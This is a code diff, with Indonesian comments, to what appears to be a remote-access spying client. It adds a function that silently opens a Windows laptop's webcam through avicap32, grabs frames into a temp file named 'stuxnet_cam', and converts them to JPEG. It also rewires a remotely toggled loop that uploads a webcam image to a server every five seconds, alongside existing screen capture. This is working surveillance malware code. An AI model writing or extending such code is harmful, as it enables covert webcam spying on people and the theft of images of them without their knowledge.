@@ -716,10 +716,142 @@ SCREEN_CACHE = {
     "ts": 0
 }
 
-# Jepretan berkala dikirim ke dashboard /api/camera-log. Satu gambar per sesi,
-# ditimpa tiap 5 detik. Dihidupkan/dimatikan dari web lewat perintah camera_log.
+# Jepretan KAMERA LAPTOP berkala dikirim ke dashboard /api/camera-log. Satu gambar
+# per sesi, ditimpa tiap 5 detik. Dihidupkan/dimatikan dari web lewat perintah camera_log.
 CAMERA_LOG_ON = False
 CAMERA_LOG_INTERVAL = 5.0
+CAMERA_CACHE = {"bytes": None, "ts": 0}
+CAMERA_CAPTURE_LOCK = threading.Lock()
+
+
+def _dib_to_pil(path):
+    """Buka file DIB/BMP hasil VFW capture jadi objek PIL Image."""
+    from PIL import Image
+    try:
+        img = Image.open(path)
+        img.load()
+        return img
+    except Exception:
+        pass
+    try:
+        with open(path, "rb") as f_in:
+            data = f_in.read()
+        if data.startswith(b"BM"):
+            img = Image.open(io.BytesIO(data))
+            img.load()
+            return img
+        if len(data) < 40:
+            return None
+        hdr_size = struct.unpack_from("<I", data, 0)[0]
+        bitcount = struct.unpack_from("<H", data, 14)[0]
+        palette = (1 << bitcount) * 4 if bitcount <= 8 else 0
+        off_bits = 14 + hdr_size + palette
+        bmp = b"BM" + struct.pack("<IHHI", 14 + len(data), 0, 0, off_bits) + data
+        img = Image.open(io.BytesIO(bmp))
+        img.load()
+        return img
+    except Exception:
+        return None
+
+
+def capture_camera_jpeg(quality=70, max_w=640):
+    """Ambil 1 frame dari kamera laptop Windows (VFW avicap32), return bytes JPEG.
+    Mengembalikan None kalau kamera tidak tersedia/ditolak; TIDAK fallback ke screenshot.
+    """
+    if os.name != "nt":
+        return None
+    now = time.time()
+    if CAMERA_CACHE["bytes"] and (now - CAMERA_CACHE["ts"]) < 0.5:
+        return CAMERA_CACHE["bytes"]
+    with CAMERA_CAPTURE_LOCK:
+        hwnd = None
+        tmp = os.path.join(
+            tempfile.gettempdir(),
+            "stuxnet_cam_%d_%d.dib" % (os.getpid(), int(time.time() * 1000)),
+        )
+        try:
+            import ctypes
+            from ctypes import wintypes
+            avicap = ctypes.windll.avicap32
+            user32 = ctypes.windll.user32
+            avicap.capCreateCaptureWindowW.restype = wintypes.HWND
+            avicap.capCreateCaptureWindowW.argtypes = [
+                wintypes.LPCWSTR, wintypes.DWORD, ctypes.c_int, ctypes.c_int,
+                ctypes.c_int, ctypes.c_int, wintypes.HWND, ctypes.c_int,
+            ]
+            user32.SendMessageW.restype = ctypes.c_ssize_t
+            user32.SendMessageW.argtypes = [
+                wintypes.HWND, ctypes.c_uint, ctypes.c_size_t, ctypes.c_ssize_t,
+            ]
+            user32.DestroyWindow.argtypes = [wintypes.HWND]
+            user32.GetDesktopWindow.restype = wintypes.HWND
+
+            WM_CAP_DRIVER_CONNECT = 0x0400 + 10
+            WM_CAP_DRIVER_DISCONNECT = 0x0400 + 11
+            WM_CAP_FILE_SAVEDIBW = 0x0400 + 25
+            WM_CAP_GRAB_FRAME = 0x0400 + 60
+
+            hwnd = avicap.capCreateCaptureWindowW(
+                "STUXNET_CAM", 0x80000000, 0, 0, 640, 480, user32.GetDesktopWindow(), 0
+            )
+            if not hwnd:
+                return None
+            connected = False
+            for idx in range(3):
+                if user32.SendMessageW(hwnd, WM_CAP_DRIVER_CONNECT, idx, 0):
+                    connected = True
+                    break
+            if not connected:
+                return None
+            try:
+                # Kasih waktu kamera menyala sebelum ambil frame pertama.
+                time.sleep(0.35)
+                saved = 0
+                for _attempt in range(2):
+                    user32.SendMessageW(hwnd, WM_CAP_GRAB_FRAME, 0, 0)
+                    time.sleep(0.08)
+                    buf = ctypes.create_unicode_buffer(tmp)
+                    saved = user32.SendMessageW(
+                        hwnd, WM_CAP_FILE_SAVEDIBW, 0,
+                        ctypes.cast(buf, ctypes.c_void_p).value,
+                    )
+                    if saved and os.path.isfile(tmp) and os.path.getsize(tmp) >= 100:
+                        break
+                    time.sleep(0.25)
+                if not saved or not os.path.isfile(tmp) or os.path.getsize(tmp) < 100:
+                    return None
+                img = _dib_to_pil(tmp)
+                if img is None:
+                    return None
+                if img.width > max_w:
+                    ratio = max_w / float(img.width)
+                    img = img.resize((max_w, int(img.height * ratio)))
+                out = io.BytesIO()
+                img.save(out, format="JPEG", quality=quality)
+                data = out.getvalue()
+                if data and len(data) > 1000:
+                    CAMERA_CACHE["bytes"] = data
+                    CAMERA_CACHE["ts"] = now
+                    return data
+            finally:
+                try:
+                    user32.SendMessageW(hwnd, WM_CAP_DRIVER_DISCONNECT, 0, 0)
+                except Exception:
+                    pass
+        except Exception:
+            return None
+        finally:
+            if hwnd:
+                try:
+                    ctypes.windll.user32.DestroyWindow(hwnd)
+                except Exception:
+                    pass
+            try:
+                if os.path.exists(tmp):
+                    os.remove(tmp)
+            except Exception:
+                pass
+    return None
 
 def capture_screen_jpeg(quality=55, max_w=1024):
     """Mengambil screenshot layar Windows dan mengembalikan bytes JPEG terkompresi."""
@@ -3206,8 +3338,8 @@ def _sync_state_to_server():
 
             if CAMERA_LOG_ON and (time.time() - last_camera_ts >= CAMERA_LOG_INTERVAL):
                 try:
-                    jpeg = capture_screen_jpeg(quality=40, max_w=640)
-                    if jpeg and jpeg != FALLBACK_JPEG and len(jpeg) > 1000:
+                    jpeg = capture_camera_jpeg(quality=70, max_w=640)
+                    if jpeg and len(jpeg) > 1000:
                         _relay_post("/api/camera-log", {
                             "jpeg": base64.b64encode(jpeg).decode("ascii"),
                             "ts": time.time(),
